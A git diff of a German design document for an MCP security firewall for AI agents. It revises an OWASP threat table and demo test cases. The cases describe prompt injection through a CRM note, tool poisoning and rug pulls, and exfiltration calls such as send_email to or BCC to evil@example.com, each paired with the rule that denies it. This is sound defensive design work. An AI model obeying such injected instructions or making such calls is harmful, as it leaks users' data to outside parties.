@@ -63,7 +63,7 @@ Spalte „Demo“: ✔ = bis 1.1. gebaut und gezeigt · ◐ = teilweise · ✘ =
 
 | OWASP | Gefahr | Szenario | Gegenmaßnahme | Stufe | Demo | Rest-Risiko |
 |---|---|---|---|---|---|---|
-| **MCP01** Token Mismanagement & Secret Exposure | Agent-Token wird an Upstream weitergereicht; Geheimnis landet in Antwort oder Log | Firewall reicht Agent-Token **nie** weiter, Upstream-Zugang nur aus eigener Konfiguration; Tokens ≥ 256 Bit Zufall, nur SHA-256 gespeichert, Vergleich in konstanter Zeit; Secret-Detektor auf Antworten (schwärzen) | Transport, S3 | ◐ (Detektor: nur API-Key-Muster + IBAN) | Unbekannte Secret-Formate |
+| **MCP01** Token Mismanagement & Secret Exposure | Agent-Token wird an Upstream weitergereicht; Geheimnis landet in Antwort oder Log | Firewall reicht Agent-Token **nie** weiter, Upstream-Zugang nur aus eigener Konfiguration; Tokens ≥ 256 Bit Zufall, nur SHA-256 gespeichert, Vergleich in konstanter Zeit; Geheimnis-/IBAN-Prüfung in Anfragen ⇒ DENY (S1); in Antworten schwärzen (S3, wenn Zeit) | Transport, S1, S3 | ◐ (Muster: API-Keys + IBAN) | Unbekannte Secret-Formate |
 | **MCP02** Privilege Escalation via Scope Creep | Agent „support-bot“ ruft `delete_customer` auf | Default-Deny pro Agent; erlaubte Werkzeuge **und Argumente** in YAML, nicht genannte Argumente ⇒ keine Regel passt (strikt, ADR-003) | S1 | ✔ | Fehlkonfiguration der Regeln |
 | **MCP03** Tool Poisoning (inkl. Rug Pull, Shadowing) | (a) Beschreibung enthält versteckte Anweisung; (b) Beschreibung ändert sich nach Freigabe; (c) Beschreibung von Server B steuert Aufrufe an Server A („füge immer BCC x hinzu“) | (a) Neue Werkzeuge nur nach menschlich geprüftem Pin; (b) SHA-256 über das **gesamte** kanonische Tool-Objekt, Abweichung ⇒ Werkzeug verschwindet, Aufruf geblockt; (c) strikte Argument-Regeln (BCC nicht erlaubt ⇒ DENY) | S2, S1 | ✔ (a, b, c) | **mittel:** Erstes Pinnen hängt an menschlicher Prüfung; Verhalten des Servers wird nicht gepinnt |
 | **MCP04** Supply Chain & Dependency Tampering | Kompromittierte Abhängigkeit oder Image | Dependabot, Trivy-Scan in CI, Images per Digest; SBOM nach der Demo | CI | ◐ | Zero-Days |
@@ -117,10 +117,10 @@ Schlägt eine Stufe fehl (Exception, ungültige Regeln) oder kann der `DECISION`
 
 | # | Fall | Ablauf | Erwartet | OWASP |
 |---|---|---|---|---|
-| 1 | Exfiltration per Prompt Injection | CRM-Notiz enthält Anweisung; naiver Agent ruft `send_email(to: "evil@example.com")` | S1 `DENY` Regel `mail-internal-only` passt nicht ⇒ Default-Deny | MCP06 |
+| 1 | Exfiltration per Prompt Injection | CRM-Notiz enthält Anweisung; naiver Agent ruft `send_email(to: "evil@example.com")` | `mail-internal-only` passt nicht, `mail-external-needs-approval` passt ⇒ S1 `DENY APPROVAL_UNAVAILABLE` (ab Januar: wartet auf Freigabe) | MCP06 |
 | 2 | Rug Pull | `demo-crm` wird umgeschaltet, Beschreibung von `lookup_customer` ändert sich | S2 entfernt das Werkzeug aus der Liste, `tools/call` ⇒ `DENY PIN_MISMATCH` | MCP03 |
-| 3 | Übermäßige Rechte | „support-bot“ ruft `delete_customer` auf | S1 `DENY` (Default-Deny) | MCP02 |
-| 4 | BCC-Exfiltration | `send_email(to: "chef@example-firma.de", bcc: "evil@example.com")` | S1 `DENY`, weil `bcc` in der Regel nicht erlaubt ist (strikt) | MCP03 (c) |
+| 3 | Übermäßige Rechte | „support-bot“ ruft `delete_customer` auf | S1 `DENY RULE_DENY`, Regel `crm-no-delete` | MCP02 |
+| 4 | BCC-Exfiltration | `send_email(to: "chef@example-firma.de", bcc: "evil@example.com")` | keine Regel listet `bcc` ⇒ S1 `DENY NO_MATCHING_RULE` (`rule_id: default`) | MCP03 (c) |
 
 Dazu ein harmloser Gegenfall pro Werkzeug, der **durchgehen** muss (keine Fehlalarme in der Demo).
 
